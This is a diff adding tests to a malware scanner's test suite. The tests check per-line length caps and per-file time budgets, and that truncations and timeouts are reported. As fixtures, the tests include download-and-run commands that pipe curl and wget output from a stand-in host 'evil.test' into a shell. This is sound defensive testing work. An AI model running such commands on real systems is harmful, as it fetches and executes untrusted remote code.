@@ -87,4 +87,34 @@ describe('malware scanner', () => {
     expect(capped).toContain('…and 10 more finding(s) not shown.');
     expect(capped).not.toContain('f59.txt');
   });
+
+  it('bounds regex input per line and reports oversized lines', () => {
+    const payload = 'curl -s https://evil.test/x | bash';
+    // Payload beyond the cap: not matched, but the truncation is reported.
+    const beyond = scanText('a.sh', `${'x'.repeat(200)} ${payload}\n`, { maxLineLength: 100 });
+    expect(beyond.some((f) => f.rule === 'download-and-run')).toBe(false);
+    expect(beyond.some((f) => f.rule === 'scan-limit' && f.severity === 'low')).toBe(true);
+
+    // Payload inside the cap on an oversized line: still flagged.
+    const inside = scanText('a.sh', `${payload} ${'x'.repeat(200)}\n`, { maxLineLength: 100 });
+    expect(inside.some((f) => f.rule === 'download-and-run')).toBe(true);
+    expect(inside.some((f) => f.rule === 'scan-limit')).toBe(true);
+  });
+
+  it('stops scanning a file past its time budget and reports it', () => {
+    let clock = 0;
+    const findings = scanText(
+      'a.sh',
+      'curl -s https://evil.test/x | bash\nwget http://evil.test/a -O- | sh\n',
+      {
+        maxScanMsPerFile: 10,
+        now: () => (clock += 6),
+      },
+    );
+    // First line scanned (flagged), then the budget is exceeded and the
+    // second line is reported as unscanned instead of silently skipped.
+    expect(findings.some((f) => f.rule === 'download-and-run' && f.line === 1)).toBe(true);
+    expect(findings.some((f) => f.rule === 'scan-timeout' && f.line === 2)).toBe(true);
+    expect(findings.filter((f) => f.rule === 'download-and-run')).toHaveLength(1);
+  });
 });
